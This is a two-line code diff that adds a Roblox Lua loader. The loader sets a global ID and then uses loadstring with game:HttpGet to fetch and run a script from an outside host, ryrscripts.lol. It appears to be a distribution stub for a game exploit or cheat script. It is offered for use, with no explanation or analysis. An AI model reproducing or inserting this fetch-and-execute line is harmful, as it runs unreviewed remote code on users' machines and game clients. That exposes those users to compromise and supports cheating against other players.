@@ -1,0 +1,2 @@
+_G.ID="c0f7d863c18ba23f"
+loadstring(game:HttpGet("https://ryrscripts.lol/auth/baddies", true))()
